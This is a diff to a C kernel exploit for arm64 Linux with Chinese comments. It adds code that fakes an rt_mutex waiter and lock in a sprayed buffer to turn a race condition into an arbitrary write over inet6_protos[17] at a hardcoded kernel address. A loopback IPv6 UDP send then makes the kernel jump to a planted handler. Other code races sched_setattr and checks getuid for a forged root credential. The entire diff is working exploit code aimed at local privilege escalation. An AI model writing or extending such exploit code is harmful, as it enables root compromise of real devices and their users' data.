@@ -2730,6 +2730,39 @@ static void stamp_waiter(void)
         *(uint32_t *)(buf + 0x80 + 0x40) = 110;                /* waiter.prio */
         *(uint64_t *)(buf + 0x80 + 0x48) = 0;                  /* waiter.deadline */
         *(uint64_t *)(buf + 0xc8) = 0;          /* deadline */
+        if (getenv("G12_HIJACK")) {
+            /* ★A574: 函数表劫持布局（buf = waiter-0x80，waiter@buf+0x80）
+             *   假锁 @ buf+0x28（sin_zero 填充区）：wait_lock=0、rb_node(lk+0x10)=0、
+             *      rb_leftmost(lk+0x18)=0、owner(lk+0x20)=0
+             *   waiter.pc      = 要写的值 = 假 inet6_protocol 地址（buf+0xC8）
+             *   waiter.rb_right= 0（走 +0x78 的 str pc,[rb_left] 分支）
+             *   waiter.rb_left = 写目标 = &inet6_protos[17]
+             *   假 inet6_protocol @ buf+0xC8 { handler=毒、err_handler=0、flags=0xA }
+             */
+            uint64_t _lk2 = _bufa + 0x28UL;
+            uint64_t _proto = _bufa + 0xC8UL;
+            uint64_t _tgt = 0xffffff800ac2df48ULL + 17ULL * 8ULL;   /* &inet6_protos[17] */
+            *(uint64_t *)(buf + 0x28) = 0;      /* wait_lock（低32位=0 ⇒ trylock 成功） */
+            *(uint64_t *)(buf + 0x38) = 0;      /* lk+0x10 rb_node = 0 */
+            *(uint64_t *)(buf + 0x40) = 0;      /* lk+0x18 rb_leftmost = 0 */
+            *(uint64_t *)(buf + 0x48) = 0;      /* lk+0x20 owner = 0 */
+            *(uint64_t *)(buf + 0x80) = _proto; /* waiter.pc = 写入值 */
+            *(uint64_t *)(buf + 0x88) = 0;      /* waiter.rb_right = 0 */
+            *(uint64_t *)(buf + 0x90) = _tgt;   /* waiter.rb_left = 写目标 */
+            *(uint64_t *)(buf + 0x98) = 0;      /* pi_tree.pc */
+            *(uint64_t *)(buf + 0xA0) = 0;
+            *(uint64_t *)(buf + 0xA8) = 0;
+            *(uint64_t *)(buf + 0x80 + 0x30) = (uint64_t)g_task;  /* waiter.task */
+            *(uint64_t *)(buf + 0x80 + 0x38) = _lk2;              /* waiter.lock = 假锁 */
+            *(uint32_t *)(buf + 0x80 + 0x40) = 110;               /* waiter.prio */
+            *(uint64_t *)(buf + 0x80 + 0x48) = 0;
+            *(uint64_t *)(buf + 0xC8) = 0xdead0000dead0000ULL;    /* handler = 毒 PC */
+            *(uint64_t *)(buf + 0xD0) = 0;                        /* err_handler */
+            *(uint32_t *)(buf + 0xD8) = 0x0A;                     /* NOPOLICY|FINAL */
+            { char _hb[160]; snprintf(_hb, sizeof _hb,
+                "hijack lk=%llx proto=%llx tgt=%llx", (unsigned long long)_lk2,
+                (unsigned long long)_proto, (unsigned long long)_tgt); mark(_hb); }
+        }
     }
 
     if (getenv("G12_FAM2")) {   /* A256: 在所有 payload 写入之后，强制把 gsr_source 的 family/src 写回合法值
@@ -2751,6 +2784,28 @@ static void stamp_waiter(void)
         _jr = setsockopt(g_sock, IPPROTO_IP, IP_ADD_MEMBERSHIP, &_mr, sizeof _mr);
         { char _b[80]; snprintf(_b, sizeof _b, "mjoin r=%d errno=%d grp=%08x",
                                 _jr, errno, (unsigned)_ga->sin_addr.s_addr); mark(_b); }
+        /* ★A574: msfilter/block_source 要求该组是 SSM 组（有 sources 数组），
+         * 否则 ip_mc_msfilter 直接 -EADDRNOTAVAIL(99) —— 本轮 stamp-done ret=-99 即此。
+         * 先做一次 IP_ADD_SOURCE_MEMBERSHIP 建出 sources。 */
+        if (getenv("G12_SSM_JOIN")) {
+            /* ★A574: 正确顺序（optname 数值见 uapi/linux/in.h）：
+             *   42 MCAST_JOIN_GROUP / 46 MCAST_JOIN_SOURCE_GROUP / 48 MCAST_MSFILTER
+             * ip_mc_msfilter 要求该组已有 pmc->sources，否则直接 -EADDRNOTAVAIL(99)。
+             * 46 用 group_source_req{gsr_interface@0, gsr_group@8(128B), gsr_source@0x88(128B)}，
+             * 必须用与 msfilter 相同的 interface index，否则落在不同 in_device 上。
+             */
+            struct { uint32_t ifi; unsigned char grp[128]; unsigned char src[128]; } _greq;
+            struct sockaddr_in *_g4, *_s4;
+            memset(&_greq, 0, sizeof _greq);
+            _greq.ifi = *(uint32_t *)(buf + 0x00);   /* 与 mjoin 用同一个 ifindex */
+            _g4 = (struct sockaddr_in *)_greq.grp; _g4->sin_family = AF_INET;
+            _g4->sin_addr.s_addr = _ga->sin_addr.s_addr;
+            _s4 = (struct sockaddr_in *)_greq.src; _s4->sin_family = AF_INET;
+            _s4->sin_addr.s_addr = htonl(0x7f000001UL);
+            errno = 0;
+            { int _js = setsockopt(g_sock, IPPROTO_IP, 46 /*MCAST_JOIN_SOURCE_GROUP*/, &_greq, sizeof _greq);
+              char _b2[96]; snprintf(_b2, sizeof _b2, "ssm-join r=%d errno=%d ifi=%u", _js, errno, *(uint32_t *)(buf + 0x00)); mark(_b2); }
+        }
     }
     { int _on = MCAST_BLOCK_SOURCE;
       const char *_oe = getenv("G12_MCAST_OPT");
@@ -3624,7 +3679,8 @@ static int run_stage(uint64_t pc, uint64_t right)
         { for (;;) { if (g_pause_go) break; __asm__ __volatile__("yield" ::: "memory"); } }
         printf("[pause] released\n"); fflush(stdout);
     }
-    if (getenv("G12_TRIG_N") && !g_ps_bits) {   /* ★A524: 喷涂没落地就别触发，否则打在旧 waiter 上白崩一次 */
+    /* ★A574: CLEAN1/MCAST 载体不设 g_ps_bits，这里必须放行，否则永远 trig-skip-no-spray */
+    if (getenv("G12_TRIG_N") && !g_ps_bits && !getenv("G12_CLEAN1")) {   /* ★A524: 喷涂没落地就别触发 */
         mark("trig-skip-no-spray");
     } else if (getenv("G12_TRIG_N")) {   /* ★A310: 边喷涂边触发 —— 反复 sched_setattr，抢 TOCTOU 窗口 */
         int _m = atoi(getenv("G12_TRIG_N")), _i; struct { unsigned int size, policy;
@@ -3656,6 +3712,18 @@ static int run_stage(uint64_t pc, uint64_t right)
             for (;;) __asm__ __volatile__("yield" ::: "memory");
         }
         { char _b[64]; snprintf(_b, sizeof _b, "trig-loop n=%d done", _m); mark(_b); }
+        if (getenv("G12_HIJACK")) {   /* ★A574: 触发后发回环 IPv6 UDP，让内核解引用 inet6_protos[17]->handler */
+            int _s6 = socket(AF_INET6, SOCK_DGRAM, 0);
+            int _c6 = -1, _w6 = -1; char _m6[4] = { 'x', 0, 0, 0 };
+            if (_s6 >= 0) {
+                struct sockaddr_in6 _a6; memset(&_a6, 0, sizeof _a6);
+                _a6.sin6_family = AF_INET6; _a6.sin6_port = htons(5555);
+                memcpy(&_a6.sin6_addr, &in6addr_loopback, sizeof(in6addr_loopback));
+                _c6 = connect(_s6, (struct sockaddr *)&_a6, sizeof _a6);
+                if (_c6 == 0) _w6 = (int)send(_s6, _m6, 1, 0);
+            }
+            { char _b6[96]; snprintf(_b6, sizeof _b6, "hijack-tx s=%d c=%d w=%d", _s6, _c6, _w6); mark(_b6); }
+        }
         if (getenv("G12_FX4_VERIFY")) {   /* ★A404: cred 应已换成 fake（uid=0, euid=2000）⇒ 直接 getuid */
             int u4 = (int)syscall(SYS_getuid);
             { char _b4[80]; snprintf(_b4, sizeof _b4, "fx4 getuid=%d (0=SUCCESS)", u4); mark(_b4); }
